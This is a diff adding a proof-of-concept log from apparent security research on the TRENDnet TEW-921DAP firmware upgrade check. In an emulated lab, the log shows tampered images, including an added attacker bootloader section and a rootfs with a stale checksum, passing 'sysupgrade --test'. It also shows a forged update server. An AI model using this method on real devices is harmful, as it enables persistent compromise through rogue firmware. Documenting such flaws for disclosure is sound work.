@@ -1,0 +1,204 @@
+@@POC-BEGIN
+ 03:02:09 up 1 min,  0 users,  load average: 2.72, 0.72, 0.24
+Linux TEW-921DAP 5.10.221 #0 SMP Mon Jul 15 22:25:54 2024 aarch64 GNU/Linux
+board_name=unknown model=linux,dummy-virt
+fw_hwid=921-IPQ6000-AP-200728-00 fw_version=2.17 fw_version_build=2.17B02
+autofw: enable=1 interval=3600 upgrade_fw_cmd=sysupgrade
+autofw default info_url=https://www.trendnet.com/autofw/TEW-921DAP/V1/firmware-info.txt
+autofw daemon running? -> 
+/proc/mtd -> dev:    size   erasesize  name;
+/etc/secret.key -> bellwether
+
+===== [1] vendor image as shipped =====
+0501f1643365706d0934c2f5a4961ee4f2d23ab05081b97c9f55f65f83acf29b  /lab/fw/official.bin
+ d0 0d fe ed
+FIT description: Flashing nor 100 10000
+Created:         Thu Jun  6 19:07:54 2024
+ Image 0 (script)
+  Description:  flash.scr
+  Created:      Thu Jun  6 19:07:54 2024
+  Type:         Script
+  Compression:  uncompressed
+  Data Size:    1734 Bytes = 1.69 kB = 0.00 MB
+  Hash algo:    crc32
+  Hash value:   898723a6
+ Image 1 (ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641)
+  Description:  openwrt-ipq-ipq60xx_64-ubi-root.img
+  Created:      Thu Jun  6 19:07:54 2024
+  Type:         Firmware
+  Compression:  uncompressed
+  Data Size:    34078720 Bytes = 33280.00 kB = 32.50 MB
+  Architecture: ARM
+  Load Address: unavailable
+  Hash algo:    crc32
+  Hash value:   eddac262
+-- 'dumpimage -c' (platform.sh:463) on the emulated board:
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+dumpimage -c exit=0
+
+===== [2] sysupgrade --test <official image> =====
+3+0 records in
+0+1 records out
+3 bytes (3B) copied, 0.001813 seconds, 1.6KB/s
+Warning: optional section "sbl1" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "sbl2" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "u-boot" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "lkboot" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "ddr-unknown" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "ssd" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "tz" missing from "/lab/fw/official.bin". Continue...
+Warning: optional section "rpm" missing from "/lab/fw/official.bin". Continue...
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+success
+sysupgrade --test exit=0
+staged sections: -rw------- 1 root root 1734 Jun 17 03:02 /tmp/script.bin;-rw------- 1 root root 34078720 Jun 17 03:02 /tmp/ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641.bin;
+
+===== [3] sysupgrade --test <attacker FIT: extra section u-boot-poc> =====
+3+0 records in
+0+1 records out
+3 bytes (3B) copied, 0.000623 seconds, 4.7KB/s
+Warning: optional section "sbl1" missing from "/lab/fw/evil_fit.bin". Continue...
+Warning: optional section "sbl2" missing from "/lab/fw/evil_fit.bin". Continue...
+Warning: optional section "lkboot" missing from "/lab/fw/evil_fit.bin". Continue...
+Warning: optional section "ddr-unknown" missing from "/lab/fw/evil_fit.bin". Continue...
+Warning: optional section "ssd" missing from "/lab/fw/evil_fit.bin". Continue...
+Warning: optional section "tz" missing from "/lab/fw/evil_fit.bin". Continue...
+Warning: optional section "rpm" missing from "/lab/fw/evil_fit.bin". Continue...
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+success
+sysupgrade --test exit=0
+-rw-------    1 root     root          1734 Jun 17 03:02 /tmp/script.bin
+-rw-------    1 root     root         65536 Jun 17 03:02 /tmp/u-boot-poc.bin
+-rw-------    1 root     root      34078720 Jun 17 03:02 /tmp/ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641.bin
+attacker marker lines inside the staged bootloader file /tmp/u-boot-poc.bin: 1
+TEW-921DAP PoC: attacker-controlled bootloader payload for partition 0:APPSBL; T
+
+===== [4] sysupgrade --test <rootfs payload replaced, FIT crc32 left stale> =====
+3+0 records in
+0+1 records out
+3 bytes (3B) copied, 0.007000 seconds, 428B/s
+Warning: optional section "sbl1" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "sbl2" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "u-boot" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "lkboot" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "ddr-unknown" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "ssd" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "tz" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+Warning: optional section "rpm" missing from "/lab/fw/tampered_nocrc.bin". Continue...
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+success
+sysupgrade --test exit=0
+-rw-------    1 root     root      34078720 Jun 17 03:02 /tmp/ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641.bin
+attacker marker lines inside the staged rootfs file: 1
+
+===== [5] sysupgrade --test <official image, one hwid character changed> =====
+|921-IPQ6000-AP-200728-0X
+3+0 records in
+0+1 records out
+3 bytes (3B) copied, 0.008872 seconds, 338B/s
+Warning: optional section "sbl1" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "sbl2" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "u-boot" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "lkboot" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "ddr-unknown" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "ssd" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "tz" missing from "/lab/fw/badhwid.bin". Continue...
+Warning: optional section "rpm" missing from "/lab/fw/badhwid.bin". Continue...
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+check_image_hwid: image_hwid=921-IPQ6000-AP-200728-0X, sys_fw_hwid=921-IPQ6000-AP-200728-00
+failed
+Image check 'platform_check_image' failed.
+sysupgrade --test exit=1
+
+===== [6] xtrace of the whole check on the attacker FIT (external commands only) =====
+exit=0
+trace lines: 311; histogram of executed commands:
+     70 local
+     25 dumpimage
+     21 export
+     19 return
+     18 grep
+     14 image_contains
+     11 echo
+     10 .
+      4 image_has_mandatory_section
+      3 sed
+      3 get_full_section_name
+      3 awk
+      2 eval
+      2 dd
+      1 wc
+      1 uci
+      1 type
+      1 read
+      1 print_sections
+      1 platform_check_image
+      1 ls
+      1 include
+      1 image_is_FIT
+      1 image_demux
+      1 get_filesize
+      1 exit
+      1 check_image_hwid
+      1 cat
+      1 ask_bool
+      1 append
+-- lines mentioning verify/sign/rsa/openssl/sha/md5/cert: 0
+-- tail of the trace (hwid compare):
+196:+ return 1
+204:+ return 1
+212:+ return 1
+220:+ return 1
+228:+ return 1
+234:+ return 1
+279:+ return 0
+281:+ dumpimage -c /lab/fw/evil_fit.bin
+286:+ check_image_hwid /lab/fw/evil_fit.bin 34148741
+290:+ dd 'if=/lab/fw/evil_fit.bin' 'skip=34148717' 'bs=1'
+297:+ echo success
+298:success
+299:+ return 0
+300:+ return 0
+
+===== [7] autofw: forged update server (HTTPS, self-signed certificate) =====
+ls: /tmp/autofw: No such file or directory
+info_url now: https://192.168.10.2:18443/autofw/TEW-921DAP/V1/firmware-info.txt
+-- control: vendor GNU wget WITH certificate validation against the same server:
+Segmentation fault
+wget (validating) exit=139
+-- 7a. autofw remote check  (same command 'autofw start' runs every interval):
+sed: /var/state/autofw: No such file or directory
+remote_check: download https://192.168.10.2:18443/autofw/TEW-921DAP/V1/firmware-info.txt failed!, error code 4
+autofw remote check exit=255 (lines: 2)
+-- forged info file as downloaded by the device:
+-- autofw remote info:
+FW Filename: 
+FW Version: 
+FW Date: 
+FW MD5: 
+FW Size: 
+FW URL: 
+ReleaseNote URL: 
+Last Check Failed Time: 156 (00:00:00 ago)
+-- 7b. autofw remote get_fw start (download of the 'new firmware'):
+get_fw_start: get fw failed!, autofw.remote.fw_url is empty
+exit=255
+get_fw_status: No get fw process!
+total 0
+-rw-rw-rw-    1 root     root             0 Jun 17 03:03 firmware-info.txt
+md5sum: can't open '/tmp/autofw/TEW921DAP_FW9.99B99.bin': No such file or directory
+device md5sum: 
+-- 7c. autofw upgrade_fw (instrumented: /lab/hook/sysupgrade logs argv, then runs the vendor
+        /sbin/sysupgrade with --test so the destructive flash stage is not entered):
+autofw upgrade_fw exit=0
+sed: bad option in substitution expression
+grep: /tmp/u-boot-poc.bin: No such file or directory
+ls: /tmp/*.bin: No such file or directory
+
+===== [8] uninstrumented: autofw upgrade_fw -> real /sbin/sysupgrade <attacker image> =====
+autofw upgrade_fw exit=0
